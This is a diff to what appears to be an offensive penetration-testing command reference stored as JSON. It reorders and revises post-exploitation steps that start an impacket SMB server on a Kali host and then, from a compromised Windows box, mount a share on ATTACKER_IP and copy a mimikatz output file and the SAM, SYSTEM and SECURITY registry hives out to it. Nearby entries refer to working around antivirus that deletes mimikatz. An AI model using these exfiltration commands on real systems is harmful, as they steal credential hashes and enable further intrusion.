@@ -20374,8 +20374,17 @@
     "shell": "ps"
    },
    {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
-    "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
+    "cmd": "impacket-smbserver s . -smb2support -username k -password k",
+    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true,
+    "env": "kali"
+   },
+   {
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
+    "explanation": "On the box: mount the Kali share and copy mk.txt. && so copy only runs when net use succeeded - error 67 'network name cannot be found' means the smbserver above isn't running yet",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd"
@@ -20396,17 +20405,8 @@
     "useWhen": "mimikatz is deleted by AV or will not run"
    },
    {
-    "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true,
-    "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam & copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys & copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
-    "explanation": "On the box: copy the hives to that share",
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam && copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys && copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
+    "explanation": "On the box: mount the Kali share and copy the hives. && so each step fails fast - stops at the first copy that can't reach the share",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
